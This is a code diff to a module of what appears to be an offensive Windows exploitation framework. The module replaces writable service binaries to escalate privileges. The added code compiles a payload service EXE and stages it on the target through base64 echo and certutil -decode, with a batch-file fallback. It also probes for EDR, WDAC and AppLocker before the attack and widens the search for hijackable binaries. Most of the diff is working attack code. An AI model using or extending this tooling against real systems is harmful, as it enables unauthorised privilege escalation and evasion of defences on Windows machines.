@@ -16,6 +16,7 @@ MITRE ATT&CK: T1574.010 (Hijack Execution Flow: Services File Permissions Weakne
 
 from __future__ import annotations
 
+import logging
 import re
 from datetime import UTC, datetime
 from typing import Any
@@ -34,6 +35,22 @@ from winxploit.core.module_result import (
     CheckResult,
     ModuleResult,
 )
+from winxploit.utils.defense_check import (
+    check_applocker_status,
+    check_edr_presence,
+    check_wdac_status,
+)
+from winxploit.utils.locale import sanitize_command_arg
+
+# Payload factory integration: generate a proper Windows service EXE that
+# registers with SCM, instead of a simple batch file wrapper.  Requires
+# MinGW cross-compiler on the attack box.
+from winxploit.payload.templates.service_exe import (
+    compile_service_exe,
+    generate_service_source,
+)
+
+logger = logging.getLogger(__name__)
 
 
 class ServiceBinaryReplace(BaseModule):
@@ -121,6 +138,18 @@ class ServiceBinaryReplace(BaseModule):
             required=False,
             default=True,
         )
+        self.register_option(
+            name="GENERATE_SERVICE_EXE",
+            description=(
+                "Generate a proper service EXE that registers with SCM "
+                "using the payload factory.  Requires MinGW cross-compiler.  "
+                "When False or MinGW unavailable, falls back to the batch "
+                "file wrapper approach."
+            ),
+            option_type=OptionType.BOOLEAN,
+            required=False,
+            default=True,
+        )
 
     # ======================================================================
     # Lifecycle
@@ -181,8 +210,18 @@ class ServiceBinaryReplace(BaseModule):
         try:
             service_name = self.get_option("SERVICE_NAME")
             payload_path = self.get_option("PAYLOAD_PATH")
-            command = self.get_option("COMMAND")
+            raw_command = self.get_option("COMMAND")
             auto_select = self.get_option("AUTO_SELECT")
+
+            # Sanitize command to prevent injection
+            command: str = ""
+            if raw_command and not payload_path:
+                try:
+                    command = sanitize_command_arg(raw_command)
+                except ValueError as ve:
+                    return ModuleResult.failure(
+                        error=f"COMMAND option contains unsafe content: {ve}"
+                    )
 
             # -- Resolve target service -----------------------------------------
             if not service_name and auto_select:
@@ -255,6 +294,8 @@ class ServiceBinaryReplace(BaseModule):
             )
 
             # -- Replace binary -------------------------------------------------
+            generate_svc_exe = self.get_option("GENERATE_SERVICE_EXE")
+
             if payload_path:
                 output_lines.append(f"[*] Uploading payload from: {payload_path}")
                 upload_success = await session.upload(payload_path, binary_path)
@@ -264,33 +305,133 @@ class ServiceBinaryReplace(BaseModule):
                         output="\n".join(output_lines),
                     )
                 output_lines.append("[+] Payload uploaded and replaced service binary")
+            elif generate_svc_exe and command:
+                # Try to generate a proper service EXE via the payload factory
+                import shutil
+                import tempfile
+                from pathlib import Path as _Path
+
+                mingw_available = shutil.which("x86_64-w64-mingw32-gcc") is not None
+                exe_generated = False
+
+                if mingw_available:
+                    output_lines.append(
+                        "[*] MinGW detected; generating proper service EXE "
+                        "with SCM registration ..."
+                    )
+                    try:
+                        svc_source = generate_service_source(
+                            command, service_name=service_name or "WinxploitSvc"
+                        )
+                        with tempfile.NamedTemporaryFile(
+                            suffix=".exe", delete=False
+                        ) as tmp:
+                            tmp_exe = _Path(tmp.name)
+                        compiled = compile_service_exe(
+                            svc_source, tmp_exe, arch="x64"
+                        )
+                        if compiled is not None and compiled.exists():
+                            # Upload the compiled EXE to replace the binary
+                            exe_bytes = compiled.read_bytes()
+                            compiled.unlink(missing_ok=True)
+                            import base64 as _b64
+                            b64_data = _b64.b64encode(exe_bytes).decode("ascii")
+                            temp_b64 = f"{binary_path}.b64"
+                            await self._exec(
+                                session,
+                                f'cmd.exe /c "echo {b64_data} > "{temp_b64}""',
+                            )
+                            dec_result = await self._exec(
+                                session,
+                                f'certutil -decode "{temp_b64}" "{binary_path}" >nul 2>&1',
+                            )
+                            await self._exec(
+                                session,
+                                f'del /f /q "{temp_b64}" 2>nul',
+                            )
+                            if dec_result[2] == 0:
+                                output_lines.append(
+                                    "[+] Service EXE deployed (proper SCM binary)"
+                                )
+                                exe_generated = True
+                            else:
+                                output_lines.append(
+                                    "[!] certutil decode failed; "
+                                    "falling back to batch wrapper"
+                                )
+                        else:
+                            tmp_exe.unlink(missing_ok=True)
+                            output_lines.append(
+                                "[!] Service EXE compilation failed; "
+                                "falling back to batch wrapper"
+                            )
+                    except Exception as exc:
+                        output_lines.append(
+                            f"[!] Service EXE generation error: {exc}; "
+                            "falling back to batch wrapper"
+                        )
+                else:
+                    output_lines.append(
+                        "[*] MinGW not available (install "
+                        "x86_64-w64-mingw32-gcc for proper service EXE); "
+                        "using batch wrapper fallback"
+                    )
+
+                if not exe_generated:
+                    # Fallback: batch wrapper (original approach)
+                    wrapper_path = binary_path.rsplit(".", 1)[0] + "_payload.bat"
+                    output_lines.append(
+                        f"[*] Creating command wrapper at: {wrapper_path}"
+                    )
+                    write_cmd = (
+                        f'cmd.exe /c "echo @echo off > "{wrapper_path}" '
+                        f'&& echo {command} >> "{wrapper_path}""'
+                    )
+                    await self._exec(session, write_cmd)
+
+                    output_lines.append(
+                        "[*] Deploying command wrapper to replace binary..."
+                    )
+                    deploy_cmd = f'copy /Y "{wrapper_path}" "{binary_path}"'
+                    dep_result = await self._exec(session, deploy_cmd)
+
+                    if dep_result[2] != 0:
+                        direct_cmd = (
+                            f'cmd.exe /c "(echo @echo off & echo {command}) > '
+                            f'"{binary_path}""'
+                        )
+                        dep_result = await self._exec(session, direct_cmd)
+                        if dep_result[2] != 0:
+                            return ModuleResult.failure(
+                                error=(
+                                    f"Failed to replace binary: "
+                                    f"{dep_result[1] or dep_result[0]}"
+                                ),
+                                output="\n".join(output_lines),
+                            )
+
+                    await self._exec(session, f'del /f "{wrapper_path}" 2>nul')
+
+                output_lines.append("[+] Service binary replaced successfully")
             else:
-                # Create a simple command wrapper using cmd.exe /c
-                # Write a batch script and point the service to it
+                # Original batch wrapper approach (GENERATE_SERVICE_EXE=False)
                 wrapper_path = binary_path.rsplit(".", 1)[0] + "_payload.bat"
                 output_lines.append(
                     f"[*] Creating command wrapper at: {wrapper_path}"
                 )
-                # Write the wrapper script
                 write_cmd = (
                     f'cmd.exe /c "echo @echo off > "{wrapper_path}" '
                     f'&& echo {command} >> "{wrapper_path}""'
                 )
                 await self._exec(session, write_cmd)
 
-                # Now copy the wrapper to the service binary location
-                # For a proper binary replacement, we use the command directly
-                # by modifying the binary with a simple technique
                 output_lines.append(
                     "[*] Deploying command wrapper to replace binary..."
                 )
-                # Create a batch file at the binary path by renaming
-                # This works when the service binary path ends with .exe
                 deploy_cmd = f'copy /Y "{wrapper_path}" "{binary_path}"'
                 dep_result = await self._exec(session, deploy_cmd)
 
                 if dep_result[2] != 0:
-                    # Fallback: try direct write
                     direct_cmd = (
                         f'cmd.exe /c "(echo @echo off & echo {command}) > '
                         f'"{binary_path}""'
@@ -392,6 +533,46 @@ class ServiceBinaryReplace(BaseModule):
 
         return success
 
+    async def pre_flight_checks(self, session: Any) -> list[str]:
+        """Check for EDR, WDAC, and AppLocker before exploitation."""
+        warnings: list[str] = []
+
+        try:
+            edr_products = await check_edr_presence(session)
+            if edr_products:
+                warnings.append(
+                    f"EDR/AV detected: {', '.join(edr_products)} — "
+                    "binary replacement and service restart will likely "
+                    "trigger alerts"
+                )
+        except Exception as exc:
+            logger.debug("EDR pre-flight check failed: %s", exc)
+
+        try:
+            wdac_enforced = await check_wdac_status(session)
+            if wdac_enforced:
+                warnings.append(
+                    "WDAC is enforcing — unsigned replacement binaries will "
+                    "likely be blocked from executing"
+                )
+        except Exception as exc:
+            logger.debug("WDAC pre-flight check failed: %s", exc)
+
+        try:
+            applocker_enabled, applocker_rules = await check_applocker_status(
+                session
+            )
+            if applocker_enabled:
+                exe_rules = applocker_rules.get("Exe", 0)
+                warnings.append(
+                    f"AppLocker is enforcing ({exe_rules} Exe rules) — "
+                    "replaced binaries may be blocked by policy"
+                )
+        except Exception as exc:
+            logger.debug("AppLocker pre-flight check failed: %s", exc)
+
+        return warnings
+
     # ======================================================================
     # Helpers
     # ======================================================================
@@ -410,15 +591,31 @@ class ServiceBinaryReplace(BaseModule):
     async def _get_service_binary_path(
         self, session: Any, service_name: str
     ) -> str:
-        """Extract the filesystem path to the service executable."""
+        """Extract the filesystem path to the service executable.
+
+        Uses locale-aware matching for the BINARY_PATH_NAME field, which
+        varies across Windows display languages.
+        """
         stdout, _, rc = await self._exec(session, f'sc qc "{service_name}"')
         if rc != 0 or not stdout:
             return ""
 
+        # Locale-aware binary path field keywords (uppercase for comparison).
+        _BINPATH_KEYWORDS = (
+            "BINARY_PATH_NAME",   # English
+            "BINÄR_PFADNAME",     # German
+            "NOM_CHEMIN_BINAIRE", # French
+            "NOMBRE_RUTA_BINARIO",# Spanish
+            "BINARY",             # Fallback partial match
+        )
+
         for line in stdout.splitlines():
-            line = line.strip()
-            if line.upper().startswith("BINARY_PATH_NAME"):
-                raw_path = line.split(":", 1)[1].strip() if ":" in line else ""
+            stripped = line.strip()
+            if not stripped or ":" not in stripped:
+                continue
+            field_name = stripped.split(":", 1)[0].strip().upper()
+            if any(kw in field_name for kw in _BINPATH_KEYWORDS):
+                raw_path = stripped.split(":", 1)[1].strip()
                 return self._extract_exe_path(raw_path)
         return ""
 
@@ -547,8 +744,14 @@ class ServiceBinaryReplace(BaseModule):
                 continue
             checked_paths.add(normalized)
 
-            # Skip system paths
-            if normalized.startswith("c:\\windows\\"):
+            # Skip only TrustedInstaller-protected system directories.
+            # Other c:\windows\ subdirectories (e.g. third-party tools
+            # installed there) may still have writable binaries, so we
+            # let the icacls check handle those.
+            if (
+                normalized.startswith("c:\\windows\\system32\\")
+                or normalized.startswith("c:\\windows\\syswow64\\")
+            ):
                 continue
 
             weaknesses = await self._check_binary_writable(session, exe_path)
